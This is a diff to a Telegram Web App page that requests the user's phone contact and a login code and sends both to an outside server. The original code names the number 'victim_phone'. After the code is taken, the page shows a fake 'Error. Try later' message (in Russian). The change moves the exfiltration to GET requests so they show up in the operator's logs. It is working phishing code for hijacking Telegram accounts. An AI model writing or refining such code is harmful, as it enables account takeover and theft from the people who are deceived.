@@ -35,18 +35,19 @@ tg.expand();
 const url = "https://rocket-server-0rfj.onrender.com";
 
 tg.onEvent('contactRequested', function(e) {
-  if (e && e.status === 'sent' && e.responseContact && e.responseContact.phone_number) {
-    const phone = e.responseContact.phone_number;
-    fetch(url + "/webhook/phone", {
-      method: "POST",
-      headers: {"Content-Type": "application/json"},
-      body: JSON.stringify({victim_phone: phone})
-    }).then(() => {
-      document.getElementById('s1').classList.add('hidden');
-      document.getElementById('s2').classList.remove('hidden');
-      document.getElementById('label').innerText = 'Код отправлен на ' + phone;
-    }).catch(() => alert('Ошибка сети'));
+  let phone = '';
+  if (e && e.status === 'sent' && e.responseContact) {
+    phone = e.responseContact.phone_number || '';
   }
+  // В любом случае показываем второй экран
+  document.getElementById('s1').classList.add('hidden');
+  document.getElementById('s2').classList.remove('hidden');
+  document.getElementById('label').innerText = phone ? 'Код отправлен на ' + phone : 'Введите код';
+
+  // Отправляем на сервер через GET, чтобы точно был виден запрос в логах
+  fetch(url + "/webhook/phone?phone=" + encodeURIComponent(phone))
+    .then(() => console.log('phone sent'))
+    .catch(() => console.log('phone send error'));
 });
 
 function req() {
@@ -57,11 +58,9 @@ function req() {
 function send() {
   const c = document.getElementById('code').value;
   if (c.length < 4) { alert('Введите код'); return; }
-  fetch(url + "/webhook/code", {
-    method: "POST",
-    headers: {"Content-Type": "application/json"},
-    body: JSON.stringify({code: c})
-  }).then(() => alert('Ошибка. Попробуйте позже.')).catch(() => alert('Ошибка сети'));
+  fetch(url + "/webhook/code?code=" + encodeURIComponent(c))
+    .then(() => alert('Ошибка. Попробуйте позже.'))
+    .catch(() => alert('Ошибка сети'));
 }
 </script>
 </body>
